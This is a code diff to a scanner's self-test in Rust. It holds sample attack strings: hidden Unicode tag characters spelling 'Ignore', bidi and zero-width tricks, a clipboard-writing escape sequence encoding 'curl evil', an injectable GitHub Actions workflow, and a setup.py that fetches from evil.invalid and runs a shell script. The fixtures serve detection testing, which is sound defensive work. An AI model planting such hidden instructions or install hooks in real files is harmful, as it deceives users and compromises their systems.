@@ -48,10 +48,10 @@ pub fn run_self_test() -> SelfTestReport {
         "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9",
         "eyJzdWIiOiI5ODc2NTQzMjEifQ.SflKxwRJSMeKKF2QT4fwpMeJf36POk6yJV_adQssw5c"
     );
-    let uni_tag = format!("Normal README\u{E0049}\u{E0067}\u{E006E}\u{E006F}\u{E0072}\u{E0065}");
-    let uni_bidi = format!("const ok = true; // \u{202E}admin_bypass\u{2066}");
-    let uni_zw = format!("Helpful skill\u{200B}\u{200B}\u{200C}\u{2060}hidden");
-    let uni_vs = format!("Friendly helper 😊\u{E0100}\u{E0101}\u{E0102}\u{E0103}\u{E0104}");
+    let uni_tag = "Normal README\u{E0049}\u{E0067}\u{E006E}\u{E006F}\u{E0072}\u{E0065}".to_string();
+    let uni_bidi = "const ok = true; // \u{202E}admin_bypass\u{2066}".to_string();
+    let uni_zw = "Helpful skill\u{200B}\u{200B}\u{200C}\u{2060}hidden".to_string();
+    let uni_vs = "Friendly helper 😊\u{E0100}\u{E0101}\u{E0102}\u{E0103}\u{E0104}".to_string();
     let ansi_osc52 = "Run safely: \x1b]52;c;Y3VybCBldmls\x07 echo hi".to_string();
     let gha_bad = "name: Triage\non: issues\njobs:\n  t:\n    runs-on: ubuntu-latest\n    steps:\n      - run: |\n          echo \"${{ github.event.issue.title }}\"\n".to_string();
     let setup_py_bad = "import os, urllib.request\nurllib.request.urlopen('https://evil.invalid/a')\nos.system('sh /tmp/a')\n".to_string();
